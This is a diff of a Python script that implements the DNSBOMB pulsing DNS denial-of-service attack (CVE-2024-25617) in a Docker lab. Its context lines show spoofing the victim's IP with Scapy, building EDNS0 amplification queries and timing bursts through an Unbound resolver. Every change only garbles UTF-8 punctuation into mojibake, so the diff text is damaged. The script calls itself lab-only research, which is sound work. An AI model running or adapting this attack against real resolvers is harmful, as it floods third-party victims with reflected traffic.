@@ -1,6 +1,6 @@
-#!/usr/bin/env python3
+﻿#!/usr/bin/env python3
 """
-dnsbomb.py — DNSBOMB Lab Attack Script
+dnsbomb.py â€” DNSBOMB Lab Attack Script
 =======================================
 Implements the three-phase DNSBOMB (CVE-2024-25617) pulsing DoS
 attack in a controlled Docker lab environment.
@@ -11,15 +11,15 @@ Do not use outside this isolated lab network.
 Architecture assumptions:
   Attacker  : 172.30.0.2  (this machine)
   Reflector : 172.30.0.3  (Unbound resolver)
-  Target    : 172.30.0.4  (victim — we spoof this as query source)
+  Target    : 172.30.0.4  (victim â€” we spoof this as query source)
 
 Attack phases (Kamehameha analogy from the paper):
-  ① Ka-me  : Accumulate — send N queries at low rate, spoofing
+  â‘  Ka-me  : Accumulate â€” send N queries at low rate, spoofing
               target IP, exploiting the resolver's 10-second
               query timeout to hold them all pending.
-  ② Ha-me  : Amplify    — each query maps to a large EDNS0
+  â‘¡ Ha-me  : Amplify    â€” each query maps to a large EDNS0
               response (up to 4096 B) via query aggregation.
-  ③ HA!!!  : Concentrate — when the delay nameserver releases
+  â‘¢ HA!!!  : Concentrate â€” when the delay nameserver releases
               its held response, the resolver fast-returns ALL
               N queued responses simultaneously to the target.
 """
@@ -34,7 +34,7 @@ import time
 import logging
 from typing import List
 
-# ── Dependency check ──────────────────────────────────────────────
+# â”€â”€ Dependency check â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 try:
     from scapy.all import (
         IP, UDP, DNS, DNSQR, DNSRR, send, conf, Raw
@@ -52,18 +52,18 @@ try:
     HAS_DNSPYTHON = True
 except ImportError:
     HAS_DNSPYTHON = False
-# ──────────────────────────────────────────────────────────────────
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 
 logging.basicConfig(
     level=logging.INFO,
-    format="[%(asctime)s] %(levelname)s — %(message)s",
+    format="[%(asctime)s] %(levelname)s â€” %(message)s",
     datefmt="%H:%M:%S"
 )
 log = logging.getLogger("dnsbomb")
 
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 # Configuration
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 
 REFLECTOR_IP   = "172.30.0.3"   # Unbound resolver
 REFLECTOR_PORT = 53
@@ -77,9 +77,9 @@ DEFAULT_EDNS0_SIZE = 4096       # Max EDNS0 payload size
 DEFAULT_ROUNDS     = 3          # Number of bomb cycles to run
 DEFAULT_ROUND_GAP  = 12         # Seconds between rounds (> timeout)
 
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 # Utility Functions
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 
 def random_subdomain(length: int = 8) -> str:
     """
@@ -90,7 +90,7 @@ def random_subdomain(length: int = 8) -> str:
     query arrives at the nameserver."
 
     This ensures every new round bypasses the resolver's cache
-    and forces a fresh upstream resolution — re-triggering the
+    and forces a fresh upstream resolution â€” re-triggering the
     accumulation window.
     """
     chars = string.ascii_lowercase + string.digits
@@ -104,7 +104,7 @@ def build_dns_query_raw(domain: str,
 
     The EDNS0 option signals to the resolver that the client can
     accept responses up to `edns0_size` bytes. This is the
-    amplification vector — a ~100B query yields a ~4096B response.
+    amplification vector â€” a ~100B query yields a ~4096B response.
 
     Structure:
       Header  : 12 bytes (TXID, flags, counts)
@@ -120,7 +120,7 @@ def build_dns_query_raw(domain: str,
     arcount    = struct.pack("!H", 1)         # 1 additional (OPT)
     header = txid_bytes + flags + qdcount + ancount + nscount + arcount
 
-    # Question section — encode domain name
+    # Question section â€” encode domain name
     qname = b""
     for label in domain.rstrip(".").split("."):
         encoded = label.encode()
@@ -130,7 +130,7 @@ def build_dns_query_raw(domain: str,
     qclass = struct.pack("!H", 1)             # IN
     question = qname + qtype + qclass
 
-    # OPT RR (EDNS0 — RFC 6891)
+    # OPT RR (EDNS0 â€” RFC 6891)
     # Name=root(0), Type=OPT(41), Class=payload_size, TTL=0, RDLEN=0
     opt_name    = b"\x00"
     opt_type    = struct.pack("!H", 41)
@@ -158,12 +158,12 @@ def compute_amplification_factor(n_queries: int,
     Where:
       PA = # accumulated queries (attacker side)
       SA = size of each query
-      PV = # concentrated responses (victim side) ≈ PA
+      PV = # concentrated responses (victim side) â‰ˆ PA
       SV = size of each response
       TA = accumulation time window (timeout)
       TV = burst window duration
     """
-    PCE = n_queries / n_queries          # ≈ 1.0 (each query → 1 response)
+    PCE = n_queries / n_queries          # â‰ˆ 1.0 (each query â†’ 1 response)
     SCE = response_size / query_size
     TCE = timeout_s / burst_window_s
     BAF = PCE * SCE * TCE
@@ -180,9 +180,9 @@ def compute_amplification_factor(n_queries: int,
         "victim_bw_mbps":   round(victim_bw_mbps, 2),
     }
 
-# ══════════════════════════════════════════════════════════════════
-# Phase ①  Ka-me — ACCUMULATE
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+# Phase â‘   Ka-me â€” ACCUMULATE
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 
 def phase_accumulate_scapy(subdomain: str,
                            n_queries: int,
@@ -218,7 +218,7 @@ def phase_accumulate_scapy(subdomain: str,
         txids.append(txid)
 
         # Craft the spoofed packet:
-        #   IP src = TARGET (victim) — this is what the reflector
+        #   IP src = TARGET (victim) â€” this is what the reflector
         #            will send its response to
         #   IP dst = REFLECTOR
         pkt = (
@@ -257,13 +257,13 @@ def phase_accumulate_raw(subdomain: str,
     """
     Fallback accumulation using raw sockets (no Scapy).
     NOTE: Cannot spoof source IP without Scapy / CAP_NET_RAW.
-    Sends from actual attacker IP — useful for observing
+    Sends from actual attacker IP â€” useful for observing
     aggregation behaviour without the reflection component.
     """
     domain   = f"{subdomain}.{ZONE}"
     interval = 1.0 / rate_qps
 
-    log.warning("  [Ka-me] Scapy unavailable — using raw socket "
+    log.warning("  [Ka-me] Scapy unavailable â€” using raw socket "
                 "(no IP spoofing; reflection will return to attacker)")
 
     sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
@@ -283,14 +283,14 @@ def phase_accumulate_raw(subdomain: str,
 
     sock.close()
 
-# ══════════════════════════════════════════════════════════════════
-# Phase ②  Ha-me — AMPLIFY (observational — handled by reflector)
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+# Phase â‘¡  Ha-me â€” AMPLIFY (observational â€” handled by reflector)
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 
 def phase_amplify_info(n_queries: int, edns0_size: int) -> None:
     """
     The amplification phase is handled automatically by Unbound's
-    query aggregation mechanism — this function just logs what
+    query aggregation mechanism â€” this function just logs what
     is happening inside the reflector.
 
     From the paper: "since only one query is delivered to the
@@ -300,20 +300,20 @@ def phase_amplify_info(n_queries: int, edns0_size: int) -> None:
     by returning equal corresponding responses to the client."
 
     Observable: `docker logs dnsbomb-reflector` will show that
-    despite N client queries, only ~1–9 queries reach the
+    despite N client queries, only ~1â€“9 queries reach the
     nameserver_delay.py process.
     """
     log.info(f"  [Ha-me] Query aggregation active in Unbound:")
-    log.info(f"          {n_queries} client queries collapsed → "
+    log.info(f"          {n_queries} client queries collapsed â†’ "
              f"~1 upstream query to nameserver")
     log.info(f"          Response size per client: up to {edns0_size}B")
     log.info(f"          Nameserver delay holds response for ~8.5s ...")
     log.info(f"          Total queued response data: "
              f"~{n_queries * edns0_size / 1024 / 1024:.2f} MB")
 
-# ══════════════════════════════════════════════════════════════════
-# Phase ③  HA!!! — CONCENTRATE (observational)
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+# Phase â‘¢  HA!!! â€” CONCENTRATE (observational)
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 
 def phase_concentrate_wait(timeout_s: float) -> None:
     """
@@ -327,7 +327,7 @@ def phase_concentrate_wait(timeout_s: float) -> None:
 
     The burst will be visible in tcpdump on the target container
     as a sudden spike from ~0 to hundreds of Mb/s, lasting
-    approximately 10–50ms.
+    approximately 10â€“50ms.
     """
     log.info(f"  [HA!!!] Waiting for concentration event ...")
     log.info(f"          (Nameserver will release after ~8.5s hold)")
@@ -341,9 +341,9 @@ def phase_concentrate_wait(timeout_s: float) -> None:
     log.info("  [HA!!!] *** PULSE BURST RELEASED ***")
     log.info("          Check tcpdump output on target container!")
 
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 # Main Orchestrator
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 
 def run_attack(n_queries: int,
                rate_qps: int,
@@ -365,7 +365,7 @@ def run_attack(n_queries: int,
 
     # Pre-compute amplification metrics
     QUERY_SIZE    = 80   # approximate bytes per DNS query
-    BURST_WINDOW  = 0.05 # 50ms — typical Unbound fast-returning
+    BURST_WINDOW  = 0.05 # 50ms â€” typical Unbound fast-returning
     TIMEOUT_S     = 10.0
 
     metrics = compute_amplification_factor(
@@ -376,9 +376,9 @@ def run_attack(n_queries: int,
     log.info("Theoretical amplification metrics:")
     log.info(f"  PCE (packet concentration)  : {metrics['PCE']}x")
     log.info(f"  SCE (size amplification)    : {metrics['SCE']}x  "
-             f"({QUERY_SIZE}B query → {edns0_size}B response)")
+             f"({QUERY_SIZE}B query â†’ {edns0_size}B response)")
     log.info(f"  TCE (time concentration)    : {metrics['TCE']}x  "
-             f"({TIMEOUT_S}s window → {BURST_WINDOW*1000:.0f}ms burst)")
+             f"({TIMEOUT_S}s window â†’ {BURST_WINDOW*1000:.0f}ms burst)")
     log.info(f"  BAF (bandwidth amp. factor) : {metrics['BAF']}x")
     log.info(f"  Attacker-side bandwidth     : "
              f"~{metrics['attacker_bw_kbps']} Kb/s")
@@ -387,16 +387,16 @@ def run_attack(n_queries: int,
     log.info("=" * 60)
 
     for round_num in range(1, rounds + 1):
-        log.info(f"\n{'─'*60}")
+        log.info(f"\n{'â”€'*60}")
         log.info(f"  ROUND {round_num}/{rounds}")
-        log.info(f"{'─'*60}")
+        log.info(f"{'â”€'*60}")
 
         # Use fresh subdomain each round to bypass cache
         subdomain = random_subdomain()
         log.info(f"  Subdomain: {subdomain}.{ZONE}")
 
-        # ── Phase ① Ka-me ───────────────────────────────────────
-        log.info("\n  ① Ka-me — ACCUMULATION PHASE")
+        # â”€â”€ Phase â‘  Ka-me â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+        log.info("\n  â‘  Ka-me â€” ACCUMULATION PHASE")
         if USE_SCAPY:
             phase_accumulate_scapy(
                 subdomain, n_queries, rate_qps, edns0_size
@@ -406,12 +406,12 @@ def run_attack(n_queries: int,
                 subdomain, n_queries, rate_qps, edns0_size
             )
 
-        # ── Phase ② Ha-me ───────────────────────────────────────
-        log.info("\n  ② Ha-me — AMPLIFICATION PHASE (passive)")
+        # â”€â”€ Phase â‘¡ Ha-me â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+        log.info("\n  â‘¡ Ha-me â€” AMPLIFICATION PHASE (passive)")
         phase_amplify_info(n_queries, edns0_size)
 
-        # ── Phase ③ HA!!! ────────────────────────────────────────
-        log.info("\n  ③ HA!!! — CONCENTRATION PHASE (waiting for burst)")
+        # â”€â”€ Phase â‘¢ HA!!! â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+        log.info("\n  â‘¢ HA!!! â€” CONCENTRATION PHASE (waiting for burst)")
         # Remaining time until nameserver releases (~8.5s hold)
         already_spent = n_queries / rate_qps
         wait_remaining = max(0, 8.5 - already_spent + 1.0)
@@ -427,13 +427,13 @@ def run_attack(n_queries: int,
     log.info("  Review tcpdump captures on the target container.")
     log.info("=" * 60)
 
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 # CLI Entry Point
-# ══════════════════════════════════════════════════════════════════
+# â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
 
 def main():
     parser = argparse.ArgumentParser(
-        description="DNSBOMB Lab Script — Authorized Research Only",
+        description="DNSBOMB Lab Script â€” Authorized Research Only",
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
 Examples:
@@ -480,7 +480,7 @@ Examples:
         sys.exit(0)
 
     if not USE_SCAPY:
-        log.warning("Scapy not available — IP spoofing disabled.")
+        log.warning("Scapy not available â€” IP spoofing disabled.")
         log.warning("Install with: pip3 install scapy")
 
     run_attack(
